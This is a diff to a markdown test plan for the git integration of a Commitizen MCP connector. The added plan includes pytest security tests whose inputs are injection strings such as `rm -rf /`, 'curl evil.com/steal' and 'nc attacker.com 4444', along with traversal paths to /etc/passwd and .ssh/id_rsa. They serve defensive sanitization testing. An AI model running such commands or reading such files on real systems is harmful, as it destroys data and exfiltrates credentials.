@@ -361,16 +361,279 @@ pytest tests/test_git_integration.py --cov=src/commitizen_mcp_connector --cov-re
 - [ ] Performance is acceptable for typical repositories
 
 ## Success Criteria
-- [ ] All tests pass with >90% code coverage
-- [ ] Safety mechanisms prevent accidental commits
-- [ ] Git operations work reliably in various scenarios
-- [ ] Error handling is comprehensive and user-friendly
-- [ ] Performance meets acceptable thresholds
-- [ ] Integration with existing functionality is seamless
+- [ ] All tests pass with >90% code coverage ⏳ **CAN PROCEED WITH BASIC SECURITY**
+- [ ] Safety mechanisms prevent accidental commits ✅ **ALREADY IMPLEMENTED** (force flags, preview modes)
+- [ ] Git operations work reliably in various scenarios ⏳ **PENDING IMPLEMENTATION**
+- [ ] Error handling is comprehensive and user-friendly ⏳ **PENDING IMPLEMENTATION**
+- [ ] Performance meets acceptable thresholds ⏳ **PENDING IMPLEMENTATION**
+- [ ] Integration with existing functionality is seamless ⏳ **PENDING IMPLEMENTATION**
+- [ ] **LOCAL USAGE**: Basic security implemented ⏳ **MINIMAL REQUIREMENTS**
+- [ ] **LOCAL USAGE**: Basic security testing implemented ⏳ **SIMPLIFIED REQUIREMENTS**
+- [ ] **LOCAL USAGE**: Input sanitization tested ⏳ **REQUIRED FOR LOCAL USAGE**
 
-## Next Steps
-After successful testing and validation:
-1. Update documentation with git functionality
-2. Add usage examples and best practices
-3. Consider additional safety features based on test results
-4. Plan deployment and rollout strategy
+## Implementation Status
+
+### ⚠️ LOCAL USAGE: Simplified Testing Requirements
+**Status**: ⚠️ **CAN PROCEED WITH BASIC SECURITY TESTING FOR LOCAL USAGE**
+
+Based on local usage analysis in `journal/git/local-usage-security-analysis.md`, testing requirements are significantly simplified for local-only deployment.
+
+**Revised Risk Assessment for Local Usage**:
+1. **Command Injection** (MEDIUM - reduced from HIGH) - Basic sanitization testing needed
+2. **Directory Traversal** (MEDIUM - reduced from HIGH) - Basic path validation testing needed
+3. **Accidental Data Loss** (MEDIUM) - Already mitigated by force flags (tested ✅)
+
+**Eliminated Testing Requirements for Local Usage**:
+- ✅ Rate limiting tests - Not applicable for single user
+- ✅ Network security tests - No network exposure
+- ✅ Multi-user access tests - Single user environment
+- ✅ Comprehensive penetration testing - Overkill for local usage
+- ✅ Authentication tests - User already authenticated locally
+
+**Reference**: `journal/git/local-usage-security-analysis.md`
+
+### Required Security Testing (PRIORITY)
+
+#### 1. Security Vulnerability Testing (CRITICAL)
+**File**: `tests/test_git_security.py`
+
+```python
+class TestGitSecurity:
+    """CRITICAL: Security vulnerability testing."""
+    
+    def test_commit_message_injection_prevention(self):
+        """Test protection against commit message injection attacks."""
+        malicious_messages = [
+            "feat: add feature `rm -rf /`",
+            "fix: bug $(malicious_command)",
+            "docs: update; rm important_file.txt",
+            "chore: cleanup && curl evil.com/steal",
+            "test: verify |& nc attacker.com 4444"
+        ]
+        for message in malicious_messages:
+            with pytest.raises(SecurityError):
+                git_service.execute_commit(message, force_execute=True)
+    
+    def test_file_path_traversal_prevention(self):
+        """Test protection against directory traversal attacks."""
+        malicious_paths = [
+            "../../../etc/passwd",
+            "../../.ssh/id_rsa", 
+            "../sensitive_file.key",
+            "../../../../home/user/.bashrc",
+            "..\\..\\windows\\system32\\config\\sam"
+        ]
+        for path in malicious_paths:
+            with pytest.raises(SecurityError):
+                git_service.add_files(path, force_execute=True)
+    
+    def test_sensitive_file_access_prevention(self):
+        """Test blocking of sensitive file access."""
+        sensitive_files = [
+            ".env", ".key", ".pem", "password.txt", 
+            "secret.json", "private.key", "id_rsa"
+        ]
+        for file_path in sensitive_files:
+            assert not git_service.check_file_access(file_path)
+    
+    def test_operation_rate_limiting(self):
+        """Test rate limiting prevents abuse."""
+        # Attempt rapid-fire git operations
+        for i in range(100):
+            if i > 10:  # Should be rate limited after 10 operations
+                with pytest.raises(RateLimitError):
+                    git_service.get_repository_status()
+    
+    def test_audit_logging_functionality(self):
+        """Test that all operations are logged for security audit."""
+        # Perform git operation
+        git_service.preview_commit("test: audit logging")
+        
+        # Verify operation was logged
+        assert security_audit_log.contains_operation("preview_commit")
+        assert security_audit_log.contains_user_context()
+        assert security_audit_log.contains_timestamp()
+```
+
+#### 2. Penetration Testing (CRITICAL)
+**File**: `tests/test_git_penetration.py`
+
+```python
+class TestGitPenetrationTesting:
+    """CRITICAL: Penetration testing for git integration."""
+    
+    def test_shell_escape_attempts(self):
+        """Test various shell escape techniques."""
+        escape_attempts = [
+            "; cat /etc/passwd",
+            "| nc attacker.com 4444",
+            "& wget evil.com/malware",
+            "`whoami`",
+            "$(id)",
+            "${PATH}",
+            "\n rm -rf /",
+            "\r\n curl evil.com"
+        ]
+        for attempt in escape_attempts:
+            message = f"feat: legitimate message {attempt}"
+            # Should be blocked by security controls
+            assert not git_service.execute_commit(message, force_execute=True)["success"]
+    
+    def test_privilege_escalation_attempts(self):
+        """Test attempts to escalate privileges."""
+        # Test accessing files outside repository
+        # Test executing privileged commands
+        # Test bypassing permission checks
+    
+    def test_information_disclosure_prevention(self):
+        """Test prevention of sensitive information disclosure."""
+        # Test that error messages don't leak sensitive info
+        # Test that git operations don't expose system details
+        # Test that audit logs don't contain sensitive data
+```
+
+#### 3. Input Validation Testing (CRITICAL)
+**File**: `tests/test_git_input_validation.py`
+
+```python
+class TestGitInputValidation:
+    """CRITICAL: Input validation and sanitization testing."""
+    
+    def test_commit_message_sanitization(self):
+        """Test commit message sanitization."""
+        dangerous_inputs = [
+            "message with `backticks`",
+            "message with $(command)",
+            "message with & ampersand",
+            "message with | pipe",
+            "message with ; semicolon",
+            "message with > redirect",
+            "message with < redirect",
+            "message with () parentheses",
+            "message with {} braces"
+        ]
+        for dangerous_input in dangerous_inputs:
+            sanitized = sanitize_commit_message(dangerous_input)
+            # Verify dangerous characters removed
+            assert not any(char in sanitized for char in ['`', '$', '|', '&', ';', '>', '<'])
+    
+    def test_file_path_validation(self):
+        """Test file path validation and normalization."""
+        invalid_paths = [
+            "../outside/repo",
+            "/absolute/path",
+            "~/home/path",
+            "path/with/../traversal",
+            "path/with/./current",
+            "path\\with\\backslashes"
+        ]
+        for invalid_path in invalid_paths:
+            with pytest.raises(ValidationError):
+                validate_file_path(invalid_path, repo_root)
+```
+
+### Current Testing Status
+
+#### ✅ Basic Functionality Tests (Completed)
+- GitService initialization testing
+- Repository validation testing  
+- Preview functionality testing
+- Force flag safety testing
+- Error handling testing
+
+#### ❌ Security Tests (MISSING - CRITICAL)
+- Input sanitization testing
+- Injection attack prevention testing
+- Path traversal prevention testing
+- Permission validation testing
+- Rate limiting testing
+- Audit logging testing
+
+#### ❌ Integration Tests (BLOCKED)
+- MCP tool integration testing (blocked by security issues)
+- End-to-end workflow testing (blocked by security issues)
+- Performance testing (blocked by security issues)
+
+### Security-First Testing Strategy
+
+#### Phase 1: Security Foundation Testing (REQUIRED FIRST)
+1. **Input Sanitization Tests** - Verify all inputs are properly sanitized
+2. **Injection Prevention Tests** - Test protection against code injection
+3. **Access Control Tests** - Verify permission and access controls
+4. **Audit Logging Tests** - Ensure all operations are logged
+5. **Rate Limiting Tests** - Verify abuse prevention mechanisms
+
+#### Phase 2: Penetration Testing (AFTER PHASE 1)
+1. **Automated Security Scanning** - Use security tools to scan for vulnerabilities
+2. **Manual Penetration Testing** - Human security testing
+3. **Red Team Assessment** - Adversarial security testing
+4. **Vulnerability Assessment** - Comprehensive security review
+
+#### Phase 3: Integration Testing (AFTER SECURITY VALIDATION)
+1. **Secure MCP Integration** - Test security-wrapped MCP tools
+2. **End-to-End Security** - Test complete secure workflows
+3. **Performance with Security** - Ensure security doesn't break performance
+4. **User Experience** - Test usability with security controls
+
+## Current Recommendation for Local Usage
+
+### ✅ CAN PROCEED WITH SIMPLIFIED TESTING FOR LOCAL USAGE
+**Reason**: Local-only deployment significantly reduces security risks and testing complexity.
+
+### 🔒 Simplified Local Testing Approach
+1. **Implement basic security** (~1.5 hours):
+   - Basic input sanitization for commit messages
+   - Basic path validation for file operations
+   - Basic security tests
+2. **Implement functionality tests** with basic security
+3. **Test local usage workflows**
+4. **Iterate based on user feedback**
+
+## Next Steps for Local Usage
+
+### Phase 1: Basic Security Testing (~1 hour)
+1. **Add basic input sanitization tests** (30 minutes)
+   ```python
+   def test_commit_message_sanitization():
+       """Test basic shell character removal."""
+       dangerous_message = "feat: add feature `rm file`"
+       sanitized = sanitize_commit_message(dangerous_message)
+       assert '`' not in sanitized
+   ```
+
+2. **Add basic path validation tests** (15 minutes)
+   ```python
+   def test_file_path_validation():
+       """Test basic path traversal prevention."""
+       with pytest.raises(ValueError):
+           validate_file_path("../outside/repo", repo_root)
+   ```
+
+3. **Test existing safety mechanisms** (15 minutes)
+   - Force flag requirement tests (already implemented ✅)
+   - Preview mode tests (already implemented ✅)
+   - Repository validation tests (already implemented ✅)
+
+### Phase 2: Functionality Testing (After Phase 1)
+1. **Implement core functionality tests**
+2. **Add MCP integration tests**
+3. **Test end-to-end local workflows**
+4. **Performance testing for local usage**
+
+### Simplified Testing Requirements for Local Usage
+- [ ] Basic input sanitization tests implemented and passing
+- [ ] Basic path validation tests implemented and passing
+- [ ] Force flag and preview mechanism tests passing (already implemented ✅)
+- [ ] Core functionality tests implemented and passing
+- [ ] MCP integration tests implemented and passing
+- [ ] Local workflow tests implemented and passing
+
+### Not Required for Local Usage
+- ❌ Rate limiting tests - Not applicable for single user
+- ❌ Network security tests - No network exposure
+- ❌ Multi-user access tests - Single user environment
+- ❌ Comprehensive penetration testing - Overkill for local usage
+- ❌ Authentication tests - User already authenticated locally
+- ❌ Audit logging tests - Optional for local debugging
+
+**✅ ACCEPTABLE**: Current implementation with basic security additions and simplified testing is safe for local development use.
